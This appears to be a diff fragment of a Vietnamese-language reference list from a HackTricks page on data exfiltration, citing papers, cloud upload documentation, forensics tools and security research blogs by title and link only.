-- [9] [QUIC-Exfil: Khai thác tính năng Preferred Address của máy chủ trong QUIC để thực hiện các cuộc tấn công đánh cắp dữ liệu](https://arxiv.org/abs/2505.05292)
+- [7] [Bộ công cụ pháp chứng Discord (trình phân tích bộ nhớ đệm)](https://github.com/jwdfir/discord_cache_parser)
+- [8] [Tải đối tượng lên bằng URL được ký trước - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: Khai thác tính năng Địa chỉ ưu tiên của máy chủ trong QUIC để thực hiện các cuộc tấn công đánh cắp dữ liệu](https://arxiv.org/abs/2505.05292)
 - [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
 - [11] [Tài liệu Rclone](https://rclone.org/docs/#configuration-encryption)
 - [12] [RubyHack – Điều tra RubyGems và RubyDoc](https://www.rubyhack.ai/)
 - [13] [Nghiên cứu bảo mật JFrog – Phân tích GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [API RubyGems.org – Các phương thức gem và webhook](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 3AM tấn công các trường học châu Âu](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
 
 {{#include ../banners/hacktricks-training.md}}
